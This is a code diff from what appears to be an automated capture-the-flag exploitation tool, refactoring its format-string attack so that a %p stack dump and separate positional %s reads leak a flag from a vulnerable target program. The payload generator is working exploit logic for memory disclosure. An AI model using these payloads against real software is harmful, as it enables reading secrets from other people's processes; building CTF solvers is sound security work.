@@ -32,8 +32,13 @@ import (
 	"github.com/MoriartyPuth/PwnProbes/internal/runner"
 )
 
-// MaxStackArgs bounds the direct positional reads and the stack dump width.
+// MaxStackArgs bounds the direct positional reads.
 const MaxStackArgs = 40
+
+// maxStackDumpWords sets the width of the %p stack dump. It is wider than the
+// positional-read bound because a string held inline on the stack can sit past
+// the first MaxStackArgs words; three bytes per word keeps it modest.
+const maxStackDumpWords = 80
 
 // Attempt records one payload, its transcript, and the flags it recovered.
 // PayloadHex is the byte-exact payload; Payload is a display copy and may contain
@@ -464,22 +469,29 @@ func hasFormatString(d detect.Report) bool {
 	return false
 }
 
+type fmtPayload struct{ name, payload string }
+
+// formatStringPayloads orders the format-string attempts from safest to most
+// direct. The stack dump cannot crash and reassembles ASCII from pointers. Each
+// positional %s read is tried on its own: batching them into one line lets an
+// early bad pointer crash the target before a later position reaches the flag.
+func formatStringPayloads() []fmtPayload {
+	payloads := []fmtPayload{{"stack_dump", strings.Repeat("%p.", maxStackDumpWords) + "\n"}}
+	for i := 1; i <= MaxStackArgs; i++ {
+		payloads = append(payloads, fmtPayload{
+			name:    fmt.Sprintf("string_read_%d", i),
+			payload: fmt.Sprintf("%%%d$s\n", i),
+		})
+	}
+	return append(payloads, fmtPayload{"leading_string_read", "%s\n"})
+}
+
 // formatStringStrategy sends leak payloads in increasing aggressiveness. The
 // stack dump rarely crashes and decodes to ASCII; the direct %s reads print a
 // flag pointer straight to stdout but can crash on a non-pointer argument, so
 // they run after the dump. Every payload is a single reproducible line.
 func (s *solver) formatStringStrategy(ctx context.Context) (bool, error) {
-	var direct strings.Builder
-	for i := 1; i <= MaxStackArgs; i++ {
-		fmt.Fprintf(&direct, "%%%d$s|", i)
-	}
-	direct.WriteByte('\n')
-	payloads := []struct{ name, payload string }{
-		{"stack_dump", strings.Repeat("%p.", MaxStackArgs) + "\n"},
-		{"direct_string_reads", direct.String()},
-		{"leading_string_read", "%s\n"},
-	}
-	for _, p := range payloads {
+	for _, p := range formatStringPayloads() {
 		if err := ctx.Err(); err != nil {
 			return false, err
 		}
